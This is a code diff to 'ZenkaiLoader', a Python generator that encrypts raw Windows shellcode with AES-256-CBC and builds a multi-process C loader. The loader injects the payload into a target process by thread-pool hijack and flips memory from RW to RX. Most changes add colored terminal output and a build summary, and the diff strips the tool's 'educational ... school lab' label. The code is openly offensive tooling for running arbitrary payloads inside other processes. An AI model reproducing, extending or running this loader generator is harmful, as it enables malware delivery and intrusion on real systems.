@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-ZenkaiLoader - educational shellcode loader generator (school lab).
+ZenkaiLoader - generate a configurable Windows x64 shellcode loader from a raw .bin.
 
 Reads a raw x64 shellcode .bin, encrypts it (AES-256-CBC, per-build key),
 and generates a complete 3-process C project (Grandparent -> Writer -> Flipper,
@@ -17,6 +17,8 @@ import os
 import shutil
 import subprocess
 import sys
+import threading
+import time
 
 # --------------------------------------------------------------------------
 # Banner (References/ascii.txt)
@@ -45,6 +47,117 @@ BANNER = (
     "./ /__|  __/ | | |   < (_| | |\n"
     "\\_____/\\___|_| |_|_|\\_\\__,_|_|\n"
 )
+
+# --------------------------------------------------------------------------
+# Terminal output helpers (colors, spinner, summary box)
+# --------------------------------------------------------------------------
+
+RESET  = "\033[0m"
+BOLD   = "\033[1m"
+DIM    = "\033[2m"
+RED    = "\033[31m"
+GREEN  = "\033[32m"
+YELLOW = "\033[33m"
+CYAN   = "\033[36m"
+
+USE_COLOR = False
+
+
+def colorize(text, code):
+    return f"{code}{text}{RESET}" if USE_COLOR else text
+
+
+def ok(msg):
+    return colorize("[+]", GREEN) + " " + msg
+
+
+def bad(msg):
+    return colorize("[-]", RED) + " " + msg
+
+
+def warn(msg):
+    return colorize("[!]", YELLOW) + " " + msg
+
+
+def path(p):
+    return colorize(str(p), CYAN)
+
+
+def dim(msg):
+    return colorize(msg, DIM)
+
+
+def _pad_plain(s, n):
+    return s + " " * max(0, n - len(s))
+
+
+_SPIN = "⠋⠙⠹⠸⠼⠴⠦⠧⠇⠏"
+
+
+def run_with_spinner(label, fn):
+    """Run fn() (which must not print) with an animated spinner."""
+    if not USE_COLOR:
+        result = fn()
+        print(ok(label + " done"))
+        return result
+
+    stop = threading.Event()
+
+    def spin():
+        i = 0
+        while not stop.is_set():
+            sys.stdout.write("\r  " + colorize(_SPIN[i % len(_SPIN)], CYAN) +
+                             " " + label + "…")
+            sys.stdout.flush()
+            time.sleep(0.08)
+            i += 1
+
+    t = threading.Thread(target=spin, daemon=True)
+    t.start()
+    try:
+        result = fn()
+    finally:
+        stop.set()
+        t.join()
+        sys.stdout.write("\r" + " " * (len(label) + 12) + "\r")
+        sys.stdout.flush()
+    print(ok(label + " done"))
+    return result
+
+
+def print_summary(args, shellcode, blob, built):
+    W = 58
+    inner = W - 2
+    border = dim
+
+    print(border("┌" + "─" * inner + "┐"))
+    title = " ZenkaiLoader — build complete "
+    print(border("│") + colorize(title.center(inner), BOLD + CYAN) + border("│"))
+    print(border("├" + "─" * inner + "┤"))
+
+    items = [
+        ("payload", f"{len(shellcode)} B → {len(blob)} B"),
+        ("cipher",  "AES-256-CBC"),
+        ("format",  args.format + (" (+ child exe)" if args.format == "dll" else "")),
+        ("exports", ", ".join(args.exports)),
+        ("section", args.section),
+        ("target",  args.target),
+        ("output",  args.out),
+    ]
+    for k, v in items:
+        line = "  " + k.ljust(8) + v
+        print(border("│") + dim(_pad_plain(line, inner)) + border("│"))
+
+    print(border("│") + " " * inner + border("│"))
+    if built:
+        for p in built:
+            line = "→ " + p
+            print(border("│") + "  " + path(_pad_plain(line, inner - 2)) + border("│"))
+    else:
+        note = "skipped build — run ./build.sh in the output dir"
+        print(border("│") + dim(_pad_plain("  " + note, inner)) + border("│"))
+    print(border("└" + "─" * inner + "┘"))
+
 
 # --------------------------------------------------------------------------
 # Pure-python AES-256 (encryption only). Verified against the NIST FIPS-197
@@ -373,24 +486,27 @@ def run_gcc(args, out_dir):
     cflags = "-I. -m64 -O1 -s -mrdrnd -DNDEBUG -DUNICODE -D_UNICODE -Wall"
     src_dir = os.path.join(out_dir, "src")
 
-    built = []
     if args.format == "dll":
         # The DLL spawns loader.exe as the Writer/Flipper child, so build both.
-        cmd_dll = (f"{cc} -shared -o ../loader.dll {src} dll_main.c {asm} {cflags}")
-        cmd_exe = (f"{cc} -municode -o ../loader.exe {src} exe_main.c {asm} {cflags}")
-        for cmd, name in ((cmd_dll, "loader.dll"), (cmd_exe, "loader.exe")):
-            print(f"[+] {cmd}")
-            r = subprocess.run(cmd, shell=True, cwd=src_dir)
-            if r.returncode != 0:
-                sys.exit(f"[-] build failed for {name}")
-            built.append(os.path.join(out_dir, name))
+        targets = [
+            (f"{cc} -shared -o ../loader.dll {src} dll_main.c {asm} {cflags}", "loader.dll"),
+            (f"{cc} -municode -o ../loader.exe {src} exe_main.c {asm} {cflags}", "loader.exe"),
+        ]
     else:
-        cmd = f"{cc} -municode -o ../loader.exe {src} exe_main.c {asm} {cflags}"
-        print(f"[+] {cmd}")
-        r = subprocess.run(cmd, shell=True, cwd=src_dir)
+        targets = [(f"{cc} -municode -o ../loader.exe {src} exe_main.c {asm} {cflags}", "loader.exe")]
+
+    built = []
+    for cmd, name in targets:
+        r = run_with_spinner(
+            f"Compiling {name}",
+            lambda cmd=cmd: subprocess.run(cmd, shell=True, cwd=src_dir,
+                                           capture_output=True, text=True),
+        )
         if r.returncode != 0:
-            sys.exit("[-] build failed")
-        built.append(os.path.join(out_dir, "loader.exe"))
+            if r.stderr:
+                sys.stderr.write(r.stderr + "\n")
+            sys.exit(bad(f"build failed for {name}"))
+        built.append(os.path.join(out_dir, name))
     return built
 
 
@@ -404,7 +520,7 @@ def self_check(out_dir, original, key_material):
     # (we only implemented encrypt; verify by re-encrypting is not enough, so
     # instead check the C source itself for the forbidden RWX flag).
     if len(blob) == 0 or len(blob) % 16 != 0:
-        sys.exit("[-] self-check: payload blob is not block-aligned")
+        sys.exit(bad("self-check: payload blob is not block-aligned"))
 
     # 2) no RWX flag anywhere in the generated C
     for root, _, files in os.walk(os.path.join(out_dir, "src")):
@@ -413,12 +529,12 @@ def self_check(out_dir, original, key_material):
                 continue
             text = open(os.path.join(root, fn), encoding="utf-8", errors="replace").read()
             if "PAGE_EXECUTE_READWRITE" in text:
-                sys.exit(f"[-] self-check: PAGE_EXECUTE_READWRITE found in {fn}")
+                sys.exit(bad(f"self-check: PAGE_EXECUTE_READWRITE found in {fn}"))
     if "PAGE_EXECUTE_READ" not in open(os.path.join(out_dir, "src", "Main.c")).read():
-        sys.exit("[-] self-check: PAGE_EXECUTE_READ (RX flip) missing from Main.c")
+        sys.exit(bad("self-check: PAGE_EXECUTE_READ (RX flip) missing from Main.c"))
 
-    print(f"[+] self-check: payload {len(original)} bytes -> {len(blob)} bytes ciphertext, "
-          f"RW -> RX only, no RWX regions")
+    print(ok(f"self-check: payload {len(original)} B → {len(blob)} B ciphertext, "
+             f"RW → RX only, no RWX regions"))
 
 
 def _read_blob_from_payload_c(path):
@@ -443,11 +559,11 @@ def warn_payload_epilogue(data):
     # bytes of the code for a 'ret' (0xC3) or 'ret imm16' (0xC2).
     tail = data[-64:]
     if 0xC3 not in tail and 0xC2 not in tail:
-        print("[!] warning: payload has no 'ret' near its end. The thread-pool hijack "
+        print(warn("payload has no 'ret' near its end. The thread-pool hijack "
               "runs the payload in the target's pool worker thread and needs a clean "
               "return to keep the target alive. Payloads that call ExitProcess/"
-              "ExitThread (e.g. the sektor7 calc.bin) will kill the target process/"
-              "thread. Use a spawn-and-return shellcode (CreateProcessA + ret).")
+              "ExitThread will kill the target process/thread. Use a "
+              "spawn-and-return shellcode (CreateProcessA + ret)."))
 
 
 def parse_target(value):
@@ -499,28 +615,36 @@ def main(argv=None):
                         help="injection target: auto, a PID, or a process name (default: auto)")
     parser.add_argument("--debug", action="store_true",
                         help="enable verbose DBG output (console + OutputDebugString)")
+    parser.add_argument("--no-color", action="store_true",
+                        help="disable colored terminal output")
 
     args = parser.parse_args(argv)
     args.hardened_children = (args.hardened_children == "on")
     args.target_mode, args.target_pid, args.target_name = parse_target(args.target)
     args.exports = [e.strip() for e in args.exports.split(",") if e.strip()]
 
+    global USE_COLOR
+    USE_COLOR = (not args.no_color) and (os.environ.get("NO_COLOR") is None) and sys.stdout.isatty()
+
     print(BANNER)
     _selftest()
 
     if not os.path.isfile(args.payload):
-        sys.exit(f"[-] payload not found: {args.payload}")
+        sys.exit(bad(f"payload not found: {args.payload}"))
     shellcode = open(args.payload, "rb").read()
     if len(shellcode) == 0:
-        sys.exit("[-] payload is empty")
-    print(f"[+] payload: {args.payload} ({len(shellcode)} bytes)")
+        sys.exit(bad("payload is empty"))
+    print(ok(f"payload: {path(args.payload)} ({len(shellcode)} B)"))
     warn_payload_epilogue(shellcode)
 
     # Encryption: AES-256-CBC, key = SHA-256(random 16-byte material), zero IV
     # (matches References aes.py + the hashed CryptDecrypt implant).
     key_material = os.urandom(16)
     key32 = hashlib.sha256(key_material).digest()
-    blob = aes256_cbc_encrypt(key32, bytes(16), pkcs7_pad(shellcode))
+    blob = run_with_spinner(
+        "Encrypting payload (AES-256-CBC)",
+        lambda: aes256_cbc_encrypt(key32, bytes(16), pkcs7_pad(shellcode)),
+    )
 
     template_src = os.path.join(os.path.dirname(os.path.abspath(__file__)),
                                 "template", "src")
@@ -550,20 +674,16 @@ def main(argv=None):
         if os.path.exists(p):
             shutil.copy2(p, args.out)
 
-    print(f"[+] generated project in {args.out}")
-    print(f"[+] exports: {', '.join(args.exports)}")
+    print(ok(f"generated project in {path(args.out)}"))
 
     self_check(args.out, shellcode, key_material)
 
+    built = []
     if args.build:
         built = run_gcc(args, args.out)
-        print("\n[+] built:")
-        for p in built:
-            print(f"    {p}")
-    else:
-        print("[+] (skipped build; run ./build.sh inside the output dir)")
 
-    print("[+] done")
+    print()
+    print_summary(args, shellcode, blob, built)
 
 
 if __name__ == "__main__":
